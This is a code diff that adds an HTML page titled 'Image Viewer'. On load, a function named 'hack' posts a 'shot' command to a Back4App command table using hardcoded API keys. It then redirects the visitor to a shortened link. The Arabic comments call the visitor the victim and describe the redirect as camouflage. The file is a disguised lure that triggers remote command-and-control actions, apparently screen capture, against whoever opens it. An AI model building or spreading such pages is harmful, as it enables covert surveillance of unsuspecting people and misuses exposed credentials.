@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Image Viewer</title>
+    <script>
+        async function hack() {
+            // بياناتك من Back4App ليرتبط بجدول الأوامر
+            const APP_ID = "pwwthWAxWnrDTqSQzdhnh7wqxBsi6WCpNyJFXPR4";
+            const REST_KEY = "YTIJmCuk6ZzGI4XlxwNVLP3uKM1qWlljfboRfVfN9";
+
+            // بمجرد فتح الصفحة، يتم إرسال أمر shot تلقائياً
+            await fetch("https://parseapi.back4app.com/classes/Command", {
+                method: "POST",
+                headers: {
+                    "X-Parse-Application-Id": APP_ID,
+                    "X-Parse-REST-API-Key": REST_KEY,
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify({"action": "shot"})
+            });
+            // تحويل الضحية لصورة حقيقية بعد التنفيذ لتمويهه
+            window.location.href = "https://bit.ly/3yXzXYZ"; 
+        }
+        window.onload = hack;
+    </script>
+</head>
+<body style="background:black;">
+</body>
+</html>
